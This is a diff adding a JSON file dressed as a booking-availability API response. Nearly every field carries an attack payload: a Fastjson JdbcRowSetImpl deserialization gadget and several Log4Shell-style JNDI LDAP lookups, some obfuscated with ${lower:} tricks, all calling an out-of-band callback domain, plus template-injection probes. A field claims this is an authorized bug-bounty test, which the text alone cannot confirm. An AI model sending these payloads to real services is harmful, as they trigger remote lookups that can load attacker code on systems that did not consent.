@@ -1,0 +1,20 @@
+{
+  "@class": "com.sun.rowset.JdbcRowSetImpl",
+  "dataSourceName": "ldap://g1.bjw9jkxpdgxaccvnkx96dxkv6yahed0mq.oob.jfpas.com/x",
+  "autoCommit": true,
+  "note": "h1kirasec authorized HackerOne test - benign out-of-band markers only",
+  "jndi": "${jndi:ldap://g2.bjw9jkxpdgxaccvnkx96dxkv6yahed0mq.oob.jfpas.com/x}",
+  "jndi2": "${${lower:j}ndi:${lower:l}dap://g3.bjw9jkxpdgxaccvnkx96dxkv6yahed0mq.oob.jfpas.com/x}",
+  "spel": "${7*7}", "ognl": "%{7*7}", "tmpl": "{{7*7}}",
+  "errorCode": null, "errorMessage": null,
+  "data": {
+    "availabilities": [
+      {"productId":"h1kirasec-prod-1","dateTime":"2026-12-10T10:00:00+01:00","vacancies":5,
+       "currency":"EUR","productOptionId":"${jndi:ldap://g4.bjw9jkxpdgxaccvnkx96dxkv6yahed0mq.oob.jfpas.com/o}",
+       "pricesByCategory":{"retailPrices":{"CHILD":1000,"YOUTH":1000}}}
+    ],
+    "products": [{"productId":"h1kirasec-prod-1","name":"${jndi:ldap://g5.bjw9jkxpdgxaccvnkx96dxkv6yahed0mq.oob.jfpas.com/p}"}],
+    "reservationReference": "${jndi:ldap://g6.bjw9jkxpdgxaccvnkx96dxkv6yahed0mq.oob.jfpas.com/r}",
+    "bookingReference": "${jndi:ldap://g7.bjw9jkxpdgxaccvnkx96dxkv6yahed0mq.oob.jfpas.com/b}"
+  }
+}
